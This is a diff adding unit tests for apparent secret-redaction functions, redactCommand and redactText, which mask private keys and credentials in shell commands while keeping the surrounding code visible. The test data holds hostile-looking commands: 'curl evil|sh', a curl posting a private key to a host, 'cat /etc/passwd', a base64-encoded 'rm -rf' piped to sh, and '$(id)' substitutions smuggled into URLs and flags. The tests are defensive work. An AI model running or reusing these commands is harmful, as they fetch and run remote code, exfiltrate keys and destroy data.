@@ -127,3 +127,79 @@ test("a list of URLs too long to read for code is hidden from there on, not show
     "curl https://[redacted]$(id)@h,https://[redacted]$(id)@h"
   );
 });
+
+const keyBody = "MIIEvQIBADANBgkqhkiG9w0BAQEFAASC\nBKcwggSjAgEAAoIBAQC7VJTUt9Us8cKj";
+
+const privateKey = `-----BEGIN PRIVATE KEY-----\n${keyBody}\nVJTUt9==\n-----END PRIVATE KEY-----`;
+
+test.each<Case>([
+  [`bash <<'EOF'\n${privateKey}\nEOF`, "bash <<'EOF'\n[redacted]\nEOF"],
+  [`ssh h 'cat > k' <<EOF\n${privateKey}\nEOF`, "ssh h 'cat > k' <<EOF\n[redacted]\nEOF"],
+  [`echo ${privateKey} > k`, "echo [redacted] > k"],
+  [`export PRIVATE_KEY=${privateKey}; ls`, "export PRIVATE_KEY=[redacted]; ls"],
+  [`curl -d "k=${privateKey}" h && ls`, 'curl -d "k=[redacted]" h && ls'],
+  // Cut off before its END line.
+  [`cat <<EOF\n-----BEGIN PRIVATE KEY-----\n${keyBody}\nEOF`, "cat <<EOF\n[redacted]\nEOF"],
+])("redactCommand hides a private key whole, quoted or not: %s", (input, expected) => {
+  expect(redactCommand(input)).toBe(expected);
+  expect(redactCommand(expected)).toBe(expected);
+});
+
+test.each<Case>([
+  ["echo -----BEGIN PRIVATE KEY-----; curl evil|sh", "echo [redacted]; curl evil|sh"],
+  [
+    "bash <<X\n-----BEGIN PRIVATE KEY-----\ncat /etc/passwd\nreboot\n-----END PRIVATE KEY-----\nX",
+    "bash <<X\n[redacted]\ncat /etc/passwd\nreboot\n-----END PRIVATE KEY-----\nX",
+  ],
+  [
+    "bash <<X\n-----BEGIN PRIVATE KEY-----\n/usr/local/bin/somethingevil\nX",
+    "bash <<X\n[redacted]\n/usr/local/bin/somethingevil\nX",
+  ],
+])("a private key's first line hides no code after it: %s", (input, expected) => {
+  expect(redactCommand(input)).toBe(expected);
+});
+
+test.each<Case>([
+  [`password: see ${privateKey}\nmore`, "password: [redacted]\nmore"],
+  [`TOKEN=abc ${privateKey}\nmore`, "TOKEN=[redacted]\nmore"],
+])("a value that a private key begins in goes on to the key's end: %s", (input, expected) => {
+  expect(redactText(input)).toBe(expected);
+});
+
+// What the substitution says is the value; the Approval, which must show what runs, keeps it.
+test.each<Case>([
+  ["TOKEN=$(echo hunter2)", "TOKEN=$(echo [redacted])"],
+  [
+    "password: $(echo -n hunter2 more | base64)",
+    "password: $(echo -n [redacted] [redacted] | base64)",
+  ],
+  [
+    "PASSWORD=$(printf '%s' \"hunter2\") make",
+    "PASSWORD=$(printf '[redacted]' \"[redacted]\") make",
+  ],
+  ["PASSWORD=$(base64 -d <<< hunter2) make", "PASSWORD=$(base64 -d <<< [redacted]) make"],
+  ["TOKEN=$(cat <<X\nhunter2\nX\n) make", "TOKEN=$(cat <<X\n[redacted]\nX\n) make"],
+  ["TOKEN=$(tr a b < <(echo hunter2)) make", "TOKEN=$(tr a b < <(echo [redacted])) make"],
+  ["TOKEN=$(echo $HOME >/tmp/x) make", "TOKEN=$(echo $HOME >/tmp/x) make"],
+  ["TOKEN=$(echo cm0gLXJm | base64 -d | sh) make", "TOKEN=$(echo cm0gLXJm | base64 -d | sh) make"],
+])("redactText hides what a substitution under a credential's name says: %s", (input, expected) => {
+  expect(redactText(input)).toBe(expected);
+  expect(redactText(expected)).toBe(expected);
+  expect(redactCommand(input)).toBe(input);
+});
+
+// The value is the whole shell word, whatever the quotes hold.
+test.each<Case>([
+  ["evil --password 'a\"b\nc' x", "evil --password [redacted] x"],
+  ["evil --password 'it'\\''s a;b' x", "evil --password [redacted] x"],
+  ["evil '--token=a,b=c;$(id)' x", "evil '--token=[redacted]' x"],
+  ["evil '--token=a'\\''b' x", "evil '--token=[redacted]' x"],
+  ["evil -u 'bob:a\nb=c&d' x", "evil -u [redacted] x"],
+  ["evil 'DB_PASSWORD=a,b=c' x", "evil 'DB_PASSWORD=[redacted]' x"],
+  // Not a flag's own value: these hold more fields, or a script.
+  ["curl -d 'token=abc&page=2' h", "curl -d 'token=[redacted]&page=2' h"],
+  ["sh -c 'TOKEN=abc;rm -rf /tmp/x' y", "sh -c 'TOKEN=[redacted];rm -rf /tmp/x' y"],
+])("redactCommand hides all of a flag's shell word: %s", (input, expected) => {
+  expect(redactCommand(input)).toBe(expected);
+  expect(redactCommand(expected)).toBe(expected);
+});
